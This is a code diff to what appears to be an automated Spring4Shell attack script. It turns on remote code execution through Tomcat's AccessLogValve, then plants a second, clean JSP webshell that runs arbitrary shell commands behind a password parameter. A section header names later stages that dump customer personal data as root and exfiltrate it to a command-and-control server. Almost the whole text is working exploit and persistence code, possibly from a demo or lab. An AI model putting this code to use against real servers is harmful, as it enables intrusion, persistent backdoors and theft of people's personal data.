@@ -15,6 +15,12 @@ import { z } from "zod/v4";
 import { TARGET_URL, C2_URL, WEBSHELL_NAME, DB, VICTIM } from "./config.js";
 
 const WEBSHELL_URL = `${TARGET_URL}/${WEBSHELL_NAME}.jsp`;
+// Once we have RCE, we drop a second, clean single-scriptlet webshell that the
+// AccessLogValve does NOT append to, and route subsequent commands through it —
+// otherwise the valve's continuous writes to shell.jsp duplicate/garble output.
+const CLEAN_WEBSHELL_NAME = `${WEBSHELL_NAME}-x`;
+const CLEAN_WEBSHELL_URL = `${TARGET_URL}/${CLEAN_WEBSHELL_NAME}.jsp`;
+let activeWebshellUrl = WEBSHELL_URL;
 
 // ---- narration --------------------------------------------------------------
 
@@ -51,7 +57,7 @@ export async function probeTarget(path) {
  * assignments, quoting and sudo all work as expected.
  */
 export async function runWebshell(cmd) {
-  const url = `${WEBSHELL_URL}?pwd=j&cmd=${encodeURIComponent(cmd)}`;
+  const url = `${activeWebshellUrl}?pwd=j&cmd=${encodeURIComponent(cmd)}`;
   try {
     const res = await fetch(url, { method: "GET" });
     const out = cleanWebshellOutput(await res.text());
@@ -126,17 +132,50 @@ export async function exploitSpring4shell() {
 
   // 2. Flush requests to make the valve write the JSP to disk. These MUST carry
   //    the injection headers too — the header-bearing request is what renders
-  //    the real <% ... %> scriptlet into shell.jsp. Then verify the shell is
-  //    live (retry — the write can lag the request).
-  for (let i = 0; i < 8; i++) {
+  //    the real <% ... %> scriptlet into shell.jsp. Retry generously: on a
+  //    freshly started pod the valve write + JSP compile can lag several seconds.
+  for (let i = 0; i < 20; i++) {
     await fetch(`${TARGET_URL}/api/health`, { headers: injectHeaders }).catch(() => {});
     const check = await runWebshell("id");
     if (/uid=/.test(check.output)) {
-      return { webshellUrl: WEBSHELL_URL, live: true, whoami: check.output.split("\n")[0] };
+      const whoami = (check.output.split("\n").find((l) => /uid=/.test(l)) || "").trim();
+      await plantCleanWebshell(); // switch to a clean, valve-free webshell
+      return { webshellUrl: activeWebshellUrl, live: true, whoami };
     }
     await sleep(700);
   }
   return { webshellUrl: WEBSHELL_URL, live: false };
+}
+
+/**
+ * The AccessLogValve keeps appending to the primary webshell (shell.jsp), so
+ * that file accumulates duplicate scriptlets + inert lines and its output is
+ * noisy/multiplied. Once we have RCE, use it to write a single clean webshell at
+ * a second path the valve never touches, then route all further commands there.
+ * Best-effort: on failure we keep using the primary shell.
+ */
+async function plantCleanWebshell() {
+  const scriptlet =
+    `<% if("j".equals(request.getParameter("pwd"))){ ` +
+    `java.io.InputStream in = Runtime.getRuntime().exec(new String[]{"/bin/sh","-c",request.getParameter("cmd")}).getInputStream(); ` +
+    `int a; byte[] b=new byte[8192]; ` +
+    `while((a=in.read(b))!=-1){ out.println(new String(b,0,a)); } } %>`;
+  const path = `/usr/local/tomcat/webapps/ROOT/${CLEAN_WEBSHELL_NAME}.jsp`;
+  // scriptlet contains no single quotes, so single-quoting it for the shell is safe.
+  await runWebshell(`printf '%s' '${scriptlet}' > ${path}`);
+  for (let i = 0; i < 8; i++) {
+    await sleep(500);
+    try {
+      const res = await fetch(`${CLEAN_WEBSHELL_URL}?pwd=j&cmd=id`);
+      const out = cleanWebshellOutput(await res.text());
+      if (/uid=/.test(out)) {
+        activeWebshellUrl = CLEAN_WEBSHELL_URL;
+        return;
+      }
+    } catch {
+      /* keep retrying */
+    }
+  }
 }
 
 // ---- stages 7+8: dump customer PII (as root) and exfiltrate to C2 -----------
